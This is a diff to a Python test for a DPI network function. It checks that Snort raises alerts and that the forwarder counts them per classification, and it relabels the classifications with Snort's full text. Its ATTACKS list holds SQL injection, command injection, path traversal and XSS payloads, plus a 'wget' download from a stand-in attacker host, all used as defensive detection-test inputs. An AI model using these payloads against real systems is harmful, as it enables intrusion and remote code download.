@@ -10,6 +10,7 @@ It checks:
   3. every forwarded message carries a DPI hop entry with its timestamps and delay
   4. Snort, capturing live on the container interface, raises the expected alerts, and
      the forwarder turns them into vnf_dpi_alerts_total metrics per classification
+     (the label is the classification text; "none" for rules without a classtype)
 
 Environment: DPI_HOST, READY_TIMEOUT (s), SKIP_ALERT_CHECK=1 (skip check 4).
 """
@@ -27,16 +28,16 @@ DPI = os.environ.get("DPI_HOST", "dpi")
 READY_TIMEOUT = int(os.environ.get("READY_TIMEOUT", "300"))
 SKIP_ALERTS = os.environ.get("SKIP_ALERT_CHECK") == "1"
 
-ATTACKS = [  # (snort classification, payload text) - the same strings as iot.rules
-    ("web-application-attack", "x' UNION SELECT password FROM users--"),
-    ("web-application-attack", "admin' OR '1'='1"),
-    ("web-application-attack", "sensor; DROP TABLE sensors;--"),
-    ("shellcode-detect",       "/bin/sh -c id"),
-    ("attempted-admin",        "$(whoami)"),
-    ("attempted-admin",        "`id`"),
-    ("web-application-attack", "../../etc/passwd"),
-    ("web-application-attack", "<script>alert(1)</script>"),
-    ("attempted-user",         "wget http://evil.example/x.sh"),
+ATTACKS = [  # (classification TEXT as Snort writes it in alert_json, payload) - same strings as iot.rules
+    ("Web Application Attack",                 "x' UNION SELECT password FROM users--"),
+    ("Web Application Attack",                 "admin' OR '1'='1"),
+    ("Web Application Attack",                 "sensor; DROP TABLE sensors;--"),
+    ("Executable code was detected",           "/bin/sh -c id"),
+    ("Attempted Administrator Privilege Gain", "$(whoami)"),
+    ("Attempted Administrator Privilege Gain", "`id`"),
+    ("Web Application Attack",                 "../../etc/passwd"),
+    ("Web Application Attack",                 "<script>alert(1)</script>"),
+    ("Attempted User Privilege Gain",          "wget http://evil.example/x.sh"),
 ]
 REPEATS = 3
 failures = []
